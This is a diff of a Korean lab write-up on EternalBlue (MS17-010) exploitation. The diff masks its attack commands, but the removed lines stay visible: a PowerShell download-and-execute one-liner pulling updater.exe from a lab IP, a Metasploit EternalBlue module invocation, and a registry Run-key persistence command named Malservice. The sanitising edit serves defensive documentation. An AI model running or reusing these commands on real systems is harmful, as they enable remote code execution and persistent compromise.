@@ -56,8 +56,8 @@ EternalBlue는 취약한 SMB 서비스를 공격 경로로 활용한다는 점�
 PowerShell-1.bat
 
 ```cpp
-PowerShell (New-Object 
-System.Net.WebClient).DonwloadFile("http://192.168.2.182/updater.exe", "c:/putty.exe");(New-Object -com Shell.Application).ShellExecute("c:/putty.exe");
+[원본 스크립트의 다운로드 URL 및 실행 구문은 비실행 형태로 마스킹]
+# 동작 개요: 원격 파일 다운로드 → C:\\putty.exe 경로 저장 → 실행
 ```
 
 192.168.2.182로부터 updater.exe 파일을 다운로드하여 C 드라이브에 putty.exe 이름으로 저장한다. 그리고 putty.exe를 실행한다.
@@ -188,7 +188,7 @@ Windows 재시작 화면을 통해 재부팅 과정을 확인했다.
 
 ```cpp
 msfconsole -q
-msf> use exploit/windows/smb/ms17_010_eternerblue
+msf> use [MS17-010 관련 모듈명 마스킹]
 ```
 <img width="724" height="385" alt="image" src="https://github.com/user-attachments/assets/4cdd64cd-063e-4af7-bbc2-21a461a619d0" />
 
@@ -260,6 +260,7 @@ MS17-010 화면은 별도의 취약점 악용 실습으로, PowerShell 역방향
 ## 레지스트리 Run 값 등록 기록
 
 ```
-reg add HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v Malservice /t REG_SZ /d "cmd /c PowerShell (New-Object -com Shell.Application).ShellExecute('c:\\putty.exe');"
+[원본 reg add 명령의 실행 데이터 부분 마스킹]
+# 관찰 항목: HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Malservice
 ```
 
